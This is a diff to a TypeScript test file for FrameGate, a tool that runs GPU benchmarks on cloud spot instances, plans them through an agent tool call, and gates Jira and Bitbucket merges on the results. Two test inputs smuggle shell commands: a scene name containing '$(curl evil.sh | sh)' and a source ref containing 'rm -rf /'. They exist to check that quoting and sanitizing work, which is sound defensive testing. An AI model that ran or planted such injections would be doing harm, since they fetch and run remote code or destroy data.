@@ -4,11 +4,19 @@ import { parseSlaFromContent, DEFAULT_SLA } from '../src/confluence/slaParser';
 import { createSandboxBenchmarkRun, evaluateRunAgainstSla } from '../src/sandbox/demoRuns';
 import {
   buildSpotGpuInstancePayload,
+  shellQuote,
   signCallbackPayload,
   verifyCallbackSignature,
 } from '../src/gcp/computeClient';
 import { DEFAULT_GPU_CONFIG } from '../src/storage/store';
-import { synthesizeExecutionPlanLocally } from '../src/agent/intentPlanner';
+import type Anthropic from '@anthropic-ai/sdk';
+import {
+  PlannerError,
+  PlannerRegistry,
+  sanitizePlannerDecisions,
+  synthesizeGpuExecutionPlan,
+} from '../src/agent/intentPlanner';
+import { parseFramegatePolicy, resolveEffectiveSla } from '../src/policy/framegatePolicy';
 import { evaluateWorkflowTransitionGate } from '../src/jira/workflowValidator';
 import { renderTelemetrySnapshotPng } from '../src/sandbox/pngGenerator';
 
@@ -132,57 +140,250 @@ describe('FrameGate GCP Spot GPU Zero-Zombie TTL & HMAC Security', () => {
     assert.match(script, /shutdown -h now/);
     assert.match(script, /--gpus all/);
   });
+
+  it('single-quotes user-controlled values in the VM startup script and forwards the project repo', () => {
+    const payload = buildSpotGpuInstancePayload({
+      config: {
+        ...DEFAULT_GPU_CONFIG,
+        gcpProjectId: 'p',
+        projectRepoUrl: 'https://github.com/acme/harbor-game',
+      },
+      instanceName: 'fg-x',
+      runId: 'run-1',
+      issueKey: 'ENG-142',
+      buildId: 'fix/water-ssr',
+      sceneName: `Harbor "dock" $(curl evil.sh | sh) it's`,
+      callbackUrl: 'https://example.atlassian.net/x1/callback',
+      callbackSecret: 'sec123',
+      projectRepoToken: 'tok-1',
+    });
+    const items = (payload.metadata as { items: Array<{ key: string; value: string }> }).items;
+    const script = items.find((i) => i.key === 'startup-script')?.value || '';
+    assert.ok(script.includes(`export SCENE_NAME='Harbor "dock" $(curl evil.sh | sh) it'\\''s'`));
+    assert.match(script, /export PROJECT_REPO_URL='https:\/\/github.com\/acme\/harbor-game'/);
+    assert.match(script, /export PROJECT_REPO_TOKEN='tok-1'/);
+    assert.match(script, /report_failure "Could not pull runner image/);
+    assert.equal(shellQuote("a'b"), `'a'\\''b'`);
+  });
 });
 
-describe('FrameGate Bilingual NL Intent Planner & Jira Workflow Gate', () => {
-  it('plans video walkthrough + screenshots + Bitbucket PR delivery from Polish or English NL intent', () => {
-    const plan = synthesizeExecutionPlanLocally({
-      intent:
-        'Odpal sim/amr-lidar, nagraj wideo przelotu kamery, zrób screenshoty Before/After i wystaw check na PR w Bitbuckecie',
-      issueKey: 'ENG-142',
-      sceneName: 'amr_warehouse_lidar',
-      sla: DEFAULT_SLA,
-      config: DEFAULT_GPU_CONFIG,
-      originSurface: 'jira',
+type FakeEvent = Record<string, unknown>;
+
+/** In-memory stand-in for the Managed Agents API surface the planner uses. */
+function fakeAgentsClient(script: { events: FakeEvent[]; failCreate?: Error }) {
+  const calls = {
+    agentsCreated: 0,
+    environmentsCreated: 0,
+    sessions: [] as Array<Record<string, unknown>>,
+    sent: [] as Array<Record<string, unknown>>,
+  };
+  const client = {
+    beta: {
+      environments: {
+        create: async () => {
+          calls.environmentsCreated += 1;
+          return { id: 'env_test' };
+        },
+      },
+      agents: {
+        create: async () => {
+          calls.agentsCreated += 1;
+          return { id: `agent_test_${calls.agentsCreated}` };
+        },
+      },
+      sessions: {
+        create: async (params: Record<string, unknown>) => {
+          if (script.failCreate) throw script.failCreate;
+          calls.sessions.push(params);
+          return { id: 'sesn_test' };
+        },
+        events: {
+          list: () => ({
+            async *[Symbol.asyncIterator]() {
+              yield* script.events;
+            },
+          }),
+          send: async (_id: string, params: Record<string, unknown>) => {
+            calls.sent.push(params);
+          },
+        },
+      },
+    },
+  };
+  return { client: client as unknown as Anthropic, calls };
+}
+
+function memoryRegistry(): PlannerRegistry & { value?: Awaited<ReturnType<PlannerRegistry['get']>> } {
+  const reg = {
+    value: undefined as Awaited<ReturnType<PlannerRegistry['get']>>,
+    get: async () => reg.value,
+    set: async (v: NonNullable<Awaited<ReturnType<PlannerRegistry['get']>>>) => {
+      reg.value = v;
+    },
+  };
+  return reg;
+}
+
+const planCtx = {
+  intent: 'Odpal sim/amr-lidar, nagraj wideo przelotu kamery i wystaw check na PR w Bitbuckecie',
+  issueKey: 'ENG-142',
+  sceneName: 'amr_warehouse_lidar',
+  sla: DEFAULT_SLA,
+  config: { ...DEFAULT_GPU_CONFIG, projectRepoUrl: 'https://github.com/acme/harbor-game' },
+  originSurface: 'jira' as const,
+};
+
+describe('FrameGate Managed-Agent Intent Planner', () => {
+  it('turns the agent submit_gpu_plan tool call into a validated execution plan', async () => {
+    const { client, calls } = fakeAgentsClient({
+      events: [
+        { type: 'user.message' },
+        { type: 'agent.tool_use', name: 'glob' },
+        {
+          type: 'agent.custom_tool_use',
+          id: 'sevt_1',
+          name: 'submit_gpu_plan',
+          input: {
+            workloadKind: 'video-flythrough',
+            sourceRef: 'sim/amr-lidar',
+            baselineRef: 'main',
+            scene: 'res://scenes/warehouse.tscn',
+            resolution: null,
+            frames: 900,
+            videoSeconds: 8,
+            requestedArtifacts: ['video', 'screenshots', 'compute-metrics'],
+            wantsBitbucketDelivery: true,
+            reasoningSteps: ['Scena warehouse.tscn istnieje w repo.', 'Użytkownik prosi o wideo.'],
+          },
+        },
+      ],
+    });
+    const registry = memoryRegistry();
+    const plan = await synthesizeGpuExecutionPlan(planCtx, {
+      client,
+      registry,
+      env: {},
+      pollIntervalMs: 1,
     });
 
+    assert.equal(plan.plannerEngine, 'claude-managed-agent');
+    assert.equal(plan.plannerSessionId, 'sesn_test');
+    assert.equal(plan.plannerInspectedRepository, true);
     assert.equal(plan.workloadKind, 'video-flythrough');
     assert.equal(plan.packaging.sourceRef, 'sim/amr-lidar');
-    assert.ok(plan.requestedArtifacts.includes('video'));
-    assert.ok(plan.requestedArtifacts.includes('screenshots'));
+    assert.deepEqual(plan.benchmark, {
+      baselineRef: 'main',
+      scene: 'res://scenes/warehouse.tscn',
+      frames: 900,
+      videoSeconds: 8,
+    });
+    // compute-metrics is not something a scene workload produces; evidence kinds are always kept.
+    assert.deepEqual(plan.requestedArtifacts, ['screenshots', 'video', 'fps-telemetry', 'logs']);
     assert.ok(plan.deliveryTargets.includes('bitbucket-merge-check'));
-    assert.ok(plan.deliveryTargets.includes('jira-workflow-gate'));
+    assert.equal(plan.packaging.containerImage, DEFAULT_GPU_CONFIG.runnerImage);
+
+    // Repository mounted for inspection, intent passed as the first message, tool call settled.
+    const session = calls.sessions[0] as { resources: Array<{ url: string }>; initial_events: unknown[] };
+    assert.equal(session.resources[0].url, 'https://github.com/acme/harbor-game');
+    assert.equal(session.initial_events.length, 1);
+    assert.equal((calls.sent[0].events as Array<{ type: string }>)[0].type, 'user.custom_tool_result');
+
+    // Agent + environment are provisioned once and reused.
+    await synthesizeGpuExecutionPlan(planCtx, { client, registry, env: {}, pollIntervalMs: 1 });
+    assert.equal(calls.agentsCreated, 1);
+    assert.equal(calls.environmentsCreated, 1);
   });
 
-  it('plans CUDA / vLLM benchmark with p50-p99 latency percentiles and zero game visuals', () => {
-    const plan = synthesizeExecutionPlanLocally({
-      intent:
-        'Benchmark vLLM Llama-3-8B AWQ on Spot L4 for feat/awq-kernel, compute token throughput, p99 latency, and TFLOPS',
-      issueKey: 'ML-88',
-      sceneName: 'vllm_llama3_8b',
-      sla: DEFAULT_SLA,
-      config: DEFAULT_GPU_CONFIG,
-      originSurface: 'rovo',
-    });
-
-    assert.equal(plan.workloadKind, 'cuda-compute');
-    assert.equal(plan.packaging.sourceRef, 'feat/awq-kernel');
-    assert.ok(plan.requestedArtifacts.includes('compute-metrics'));
-    assert.equal(plan.requestedArtifacts.includes('screenshots'), false);
-
-    const run = createSandboxBenchmarkRun({
-      issueKey: 'ML-88',
-      buildId: plan.packaging.sourceRef,
-      sceneName: 'vllm_llama3_8b',
-      sla: DEFAULT_SLA,
-      intent: plan.intent,
-      plan,
-    });
-    assert.equal(run.status, 'SHIP');
-    assert.equal(run.computeResults?.p99LatencyMs, 31.2);
-    assert.ok((run.consoleLines || []).length >= 4);
+  it('refuses to plan without ANTHROPIC_API_KEY (no keyword fallback)', async () => {
+    await assert.rejects(
+      synthesizeGpuExecutionPlan(planCtx, { registry: memoryRegistry(), env: {} }),
+      (err: Error) => err instanceof PlannerError && /ANTHROPIC_API_KEY/.test(err.message)
+    );
   });
 
+  it('fails when the agent ends its turn without submitting a plan', async () => {
+    const { client } = fakeAgentsClient({
+      events: [{ type: 'session.status_idle', stop_reason: { type: 'end_turn' } }],
+    });
+    await assert.rejects(
+      synthesizeGpuExecutionPlan(planCtx, { client, registry: memoryRegistry(), env: {}, pollIntervalMs: 1 }),
+      (err: Error) => err instanceof PlannerError && /without submitting a plan/.test(err.message)
+    );
+  });
+
+  it('rejects a submitted plan with an unknown workload and drops malformed optional fields', () => {
+    assert.throws(() => sanitizePlannerDecisions({ workloadKind: 'mine-bitcoin' }), PlannerError);
+    const d = sanitizePlannerDecisions({
+      workloadKind: 'cuda-compute',
+      sourceRef: 'feat/awq; rm -rf /',
+      scene: 'res://x.tscn',
+      requestedArtifacts: ['screenshots'],
+      reasoningSteps: 'not-a-list',
+    });
+    assert.equal(d.sourceRef, undefined);
+    assert.deepEqual(d.benchmark, {});
+    assert.deepEqual(d.requestedArtifacts, ['compute-metrics', 'logs']);
+    assert.deepEqual(d.reasoningSteps, []);
+  });
+});
+
+describe('FrameGate .framegate.yml policy & gate thresholds', () => {
+  const yml = `
+version: 1
+sla:
+  minAvgFps: 90
+  maxVramGb: 4.5
+  maxVisualDiffPct: 1.5
+  minOnePercentLowFps: fast
+  maxFrobnication: 3
+benchmark:
+  project: game
+  scene: res://main.tscn
+  resolution: 2560x1440
+  frames: 900
+  baselineRef: release/1.2
+`;
+
+  it('parses thresholds and benchmark settings, reporting invalid entries', () => {
+    const policy = parseFramegatePolicy(yml);
+    assert.deepEqual(policy.sla, { minAvgFps: 90, maxVramGb: 4.5, maxVisualDiffPct: 1.5 });
+    assert.equal(policy.benchmark.resolution, '2560x1440');
+    assert.equal(policy.benchmark.baselineRef, 'release/1.2');
+    assert.equal(policy.warnings.length, 2);
+    assert.throws(() => parseFramegatePolicy('sla: [unclosed'), /not valid YAML/);
+  });
+
+  it('applies repository thresholds over the Confluence SLA and gates on them', () => {
+    const { sla, warnings } = resolveEffectiveSla(DEFAULT_SLA, { raw: yml });
+    assert.equal(sla.minAvgFps, 90);
+    assert.equal(sla.minOnePercentLowFps, DEFAULT_SLA.minOnePercentLowFps);
+    assert.deepEqual(sla.overriddenByRepoPolicy, ['minAvgFps', 'maxVramGb', 'maxVisualDiffPct']);
+    assert.equal(warnings.length, 2);
+
+    const metrics = { avgFps: 78, onePercentLowFps: 60, peakVramGb: 4.0, shaderErrors: 0, visualDiffPct: 0.4 };
+    assert.equal(evaluateRunAgainstSla(metrics, DEFAULT_SLA, 'b', 's').status, 'SHIP');
+    const strict = evaluateRunAgainstSla(metrics, sla, 'b', 's');
+    assert.equal(strict.status, 'BLOCK');
+    assert.match(strict.summary, /78\.0 FPS < 90 FPS/);
+
+    const diff = evaluateRunAgainstSla({ ...metrics, avgFps: 120, visualDiffPct: 4.39 }, sla, 'b', 's');
+    assert.equal(diff.status, 'BLOCK');
+    assert.match(diff.summary, /4\.39% of pixels > 1\.5% allowed/);
+  });
+
+  it('blocks on a runner error and on software rendering regardless of numbers', () => {
+    const ok = { avgFps: 200, onePercentLowFps: 150, peakVramGb: 1, shaderErrors: 0 };
+    const failed = evaluateRunAgainstSla({ ...ok, error: "Cannot fetch ref 'nope'" }, DEFAULT_SLA, 'nope', 's');
+    assert.equal(failed.status, 'BLOCK');
+    assert.match(failed.summary, /Cannot fetch ref/);
+    assert.equal(
+      evaluateRunAgainstSla({ ...ok, softwareRendering: true }, DEFAULT_SLA, 'b', 's').status,
+      'BLOCK'
+    );
+  });
+});
+
+describe('FrameGate Jira Workflow Gate', () => {
   it('blocks Jira transition to Done on unverified or BLOCKED GPU run and allows on SHIP', () => {
     const emptyGate = evaluateWorkflowTransitionGate('ENG-142', [], DEFAULT_SLA);
     assert.equal(emptyGate.result, false);
